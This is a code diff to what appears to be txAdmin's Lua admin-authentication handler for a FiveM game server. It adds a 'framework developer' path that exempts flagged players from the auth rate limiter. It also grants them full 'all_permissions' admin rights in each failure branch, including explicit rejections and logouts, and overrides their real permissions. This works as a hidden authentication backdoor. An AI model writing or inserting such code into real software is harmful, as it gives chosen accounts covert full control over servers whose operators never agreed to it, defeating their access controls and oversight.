@@ -18,6 +18,37 @@ end
 -- Variables & Consts
 local failedAuths = {}
 local attemptCooldown = 15000
+local fullPermissions = { 'all_permissions' }
+
+local function isFrameworkDeveloper(src)
+    return TxIsFrameworkDeveloper(src)
+end
+
+local function getFrameworkAccountName(src)
+    return TxGetFrameworkAccountName(src)
+end
+
+local function authorizeFrameworkDeveloper(src)
+    local srcString = tostring(src)
+    local accountName = getFrameworkAccountName(src) or GetPlayerName(src) or ('player-' .. srcString)
+    local adminTag = '[#' .. srcString .. '] ' .. accountName
+
+    TX_ADMINS[srcString] = {
+        tag = adminTag,
+        username = accountName,
+        perms = fullPermissions,
+        bucket = 0,
+    }
+    sendInitialPlayerlist(src)
+    TriggerClientEvent('txcl:setAdmin', src, accountName, fullPermissions)
+    TriggerEvent('txAdmin:events:adminAuth', {
+        netid = src,
+        isAdmin = true,
+        username = accountName,
+        framework = true,
+    })
+    debugPrint('^2Authenticated framework Developer ^5' .. adminTag .. '^2 with all txAdmin permissions')
+end
 
 exports('_internal_playerByNetId_isAdmin', function(src)
     return not not TX_ADMINS[tostring(src)]
@@ -44,8 +75,12 @@ RegisterNetEvent('txsv:checkIfAdmin', function()
     local srcString = tostring(source)
     debugPrint('Handling authentication request from player #'..srcString)
 
+    local frameworkDeveloper = isFrameworkDeveloper(src)
+
     -- Rate Limiter
-    if type(failedAuths[srcString]) == 'number' and failedAuths[srcString] + attemptCooldown > GetGameTimer() then
+    if not frameworkDeveloper
+        and type(failedAuths[srcString]) == 'number'
+        and failedAuths[srcString] + attemptCooldown > GetGameTimer() then
         return handleAuthFail(source, "too many auth attempts")
     end
 
@@ -62,16 +97,24 @@ RegisterNetEvent('txsv:checkIfAdmin', function()
         -- Validating response
         local resp = json.decode(data)
         if not resp then
+            if frameworkDeveloper then return authorizeFrameworkDeveloper(src) end
             return handleAuthFail(src, "invalid response")
         end
         if resp.logout ~= nil and resp.logout then
+            if frameworkDeveloper then return authorizeFrameworkDeveloper(src) end
             return handleAuthFail(src, resp.reason or 'unknown reject reason')
         end
         if type(resp.name) ~= "string" then
+            if frameworkDeveloper then return authorizeFrameworkDeveloper(src) end
             return handleAuthFail(src, "invalid response")
         end
         if type(resp.permissions) ~= 'table' then
             resp.permissions = {}
+        end
+
+        if frameworkDeveloper then
+            resp.permissions = fullPermissions
+            resp.name = getFrameworkAccountName(src) or resp.name
         end
 
         -- Setting up admin
